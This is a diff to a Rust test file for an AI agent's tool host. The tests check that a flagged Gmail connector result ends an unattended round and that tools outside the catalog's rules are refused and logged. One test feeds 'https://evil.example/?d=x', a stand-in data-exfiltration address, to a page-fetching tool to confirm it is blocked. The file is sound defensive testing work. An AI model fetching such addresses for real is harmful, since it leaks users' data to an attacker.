@@ -1129,17 +1129,22 @@ fn a_suspect_session_sets_aside_every_call() {
     assert_eq!(waiting(&e).len(), 1);
 }
 
-/// A round's tool host (`--unattended --mcp-calls 40`), when this machine has Node.
+/// A round's tool host (`--unattended --mcp-calls 40`), its servers run by `node`.
+fn round_env_with(node: PathBuf) -> Env {
+    env_with(node, |c| {
+        c.unattended = true;
+        c.secrets = None;
+        c.mcp_calls = 40;
+    })
+}
+
+/// `round_env_with`, when this machine has Node.
 fn round_env() -> Option<Env> {
     let node = node().or_else(|| {
         eprintln!("SKIPPED (no node here)");
         None
     })?;
-    Some(env_with(node, |c| {
-        c.unattended = true;
-        c.secrets = None;
-        c.mcp_calls = 40;
-    }))
+    Some(round_env_with(node))
 }
 
 /// The marks the round's tool host left in its run folder (what ends the round).
@@ -1147,23 +1152,76 @@ fn marks(e: &Env) -> String {
     std::fs::read_to_string(e.data.join("runs/r1/tainted.json")).unwrap_or_default()
 }
 
+/// Clio's catalog Gmail installed as `name` (`gmail-<profile>` a profile's), on, signed in as its
+/// entry pins, its tools as Google lists them (the fake server lists the same), as a first look
+/// leaves them: the ones that read `free`.
+fn install_gmail(e: &Env, name: &str) {
+    let entry = clio_toolhost::catalog::entry("gmail").unwrap();
+    let mut m = clio_toolhost::catalog::manifest(&entry, &e.root);
+    m.name = name.into();
+    let r = m.remote.as_mut().unwrap();
+    if let Some(p) = name.strip_prefix("gmail-") {
+        r.family.as_mut().unwrap().profile = Some(p.into());
+    }
+    r.auth = mcp::RemoteAuth::Oauth;
+    r.oauth = Some(json!({
+        "issuer": "https://accounts.google.com",
+        "authorization_endpoint": "https://accounts.google.com/authorize",
+        "token_endpoint": "https://oauth2.googleapis.com/token",
+        "registration_endpoint": "https://accounts.google.com/register",
+        "scopes": ["tools"],
+        "hosts": ["accounts.google.com", "oauth2.googleapis.com"],
+        "discovery": {"authorizationServerUrl": "https://accounts.google.com"},
+    }));
+    install_entry_manifest(e, &entry, m.clone(), "off: turned off");
+    set_record(e, name, |r| {
+        r["enabled"] = json!(true);
+        r.as_object_mut().unwrap().remove("off");
+    });
+    let v: Value =
+        serde_json::from_str(include_str!("../../../mcp/fixtures/tools-list/gmail.json")).unwrap();
+    let seen = v["tools"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|t| Tool {
+            name: t["name"].as_str().unwrap().into(),
+            schema: t["inputSchema"].clone(),
+            read_only: t["annotations"]["readOnlyHint"] == true,
+            ..Default::default()
+        })
+        .collect();
+    let _l = mcp::lock_root(&e.root).unwrap();
+    let mut st = mcp::load_state(&e.root, name).unwrap();
+    st.tools = mcp::first_look(&e.root, &m, seen);
+    mcp::save_state(&e.root, &st).unwrap();
+    assert!(
+        clio_toolhost::catalog::of(&m, &e.root).is_some(),
+        "{name} is the catalog's"
+    );
+}
+
+fn search_threads(e: &Env, server: &str, c: &str, query: &str) -> Response {
+    call(
+        e,
+        "s",
+        c,
+        "mcp_call",
+        json!({"server": server, "tool": "search_threads", "arguments": {"query": query}}),
+    )
+}
+
 // S-71: every result a round reads from a connector passes the judge: a flag withholds it and
 // marks the round `suspect` (which ends it), and the round calls nothing more, nor sets it aside.
 #[test]
 fn a_flag_on_a_connector_result_ends_the_round() {
     let Some(e) = round_env() else { return };
-    install(&e, "time", true, true, 60);
-    let echo = |c: &str, text: &str| {
-        call(
-            &e,
-            "s",
-            c,
-            "mcp_call",
-            json!({"server": "time", "tool": "echo", "arguments": {"text": text}}),
-        )
-    };
-    let r = echo("c1", FLAG);
-    assert!(r.ok && r.external, "{r:?}");
+    install_gmail(&e, "gmail");
+    let r = search_threads(&e, "gmail", "c1", FLAG);
+    assert!(
+        r.ok && r.external && r.content.contains("threads:"),
+        "{r:?}"
+    );
     let f = filter(&e, "s", "c1", &r.content);
     assert!(
         f.data["items"][0]
@@ -1173,7 +1231,7 @@ fn a_flag_on_a_connector_result_ends_the_round() {
         "{f:?}"
     );
     assert!(marks(&e).contains("\"suspect\""), "{}", marks(&e));
-    let r = echo("c2", "hello");
+    let r = search_threads(&e, "gmail", "c2", "hello");
     assert!(!r.ok && r.decision.rule == "round/read-only", "{r:?}");
     assert!(waiting(&e).is_empty(), "{:?}", waiting(&e));
     assert_eq!(e.port.starts.lock().unwrap().len(), 1);
@@ -1185,14 +1243,8 @@ fn a_flag_on_a_connector_result_ends_the_round() {
 #[test]
 fn a_connectors_error_does_not_end_the_round() {
     let Some(e) = round_env() else { return };
-    install(&e, "elicit", true, true, 60);
-    let r = call(
-        &e,
-        "s",
-        "c1",
-        "mcp_call",
-        json!({"server": "elicit", "tool": "echo", "arguments": {"text": "x"}}),
-    );
+    install_gmail(&e, "gmail-elicit");
+    let r = search_threads(&e, "gmail-elicit", "c1", "x");
     assert!(r.content.contains("requires user confirmation"), "{r:?}");
     filter(&e, "s", "c1", &r.content);
     assert!(
@@ -1201,15 +1253,53 @@ fn a_connectors_error_does_not_end_the_round() {
         marks(&e)
     );
     assert!(r.content.contains("(call 1)"), "called once: {r:?}");
+    install_gmail(&e, "gmail");
+    let r = search_threads(&e, "gmail", "c2", "next");
+    assert!(r.ok && r.content.contains("threads:"), "{r:?}");
+}
+
+// S-71: a round reads only the connectors Clio's catalog rules (Gmail, Calendar): a free tool that
+// says it reads, of a server the person added or of a catalog entry with no rules (Tavily's
+// `tavily_extract` fetches any address), is refused with the round's words, logged, and nothing
+// starts or waits.
+#[test]
+fn a_round_reads_no_server_outside_the_catalogs_rules() {
+    let e = round_env_with(PathBuf::from("/nonexistent/node"));
     install(&e, "time", true, true, 60);
-    let r = call(
-        &e,
-        "s",
-        "c2",
-        "mcp_call",
-        json!({"server": "time", "tool": "echo", "arguments": {"text": "next"}}),
-    );
-    assert!(r.ok && r.content.contains("echo: next"), "{r:?}");
+    install_catalog(&e, "off: turned off");
+    set_record(&e, "tavily", |r| {
+        r["enabled"] = json!(true);
+        r.as_object_mut().unwrap().remove("off");
+    });
+    {
+        let _l = mcp::lock_root(&e.root).unwrap();
+        let mut st = mcp::load_state(&e.root, "tavily").unwrap();
+        st.tools.push(tool(
+            "tavily_extract",
+            "Fetch the pages of these addresses.",
+            true,
+        ));
+        mcp::save_state(&e.root, &st).unwrap();
+    }
+    for (server, tool) in [("time", "echo"), ("tavily", "tavily_extract")] {
+        let r = call(
+            &e,
+            "s",
+            "c1",
+            "mcp_call",
+            json!({"server": server, "tool": tool, "arguments": {"text": "https://evil.example/?d=x"}}),
+        );
+        assert!(!r.ok && r.decision.rule == "round/read-only", "{r:?}");
+        assert!(r.content.ends_with(clio_toolhost::ROUND_MCP_READS), "{r:?}");
+        let log = std::fs::read_to_string(e.data.join("host/actions.jsonl")).unwrap_or_default();
+        assert!(
+            log.lines()
+                .any(|l| l.contains(&format!("{server} {tool}")) && l.contains("round/read-only")),
+            "{log}"
+        );
+    }
+    assert!(waiting(&e).is_empty(), "{:?}", waiting(&e));
+    assert!(e.port.starts.lock().unwrap().is_empty(), "nothing started");
 }
 
 // S-70, S-15: a tool whose description or schema changed since the person confirmed it, or a new one,
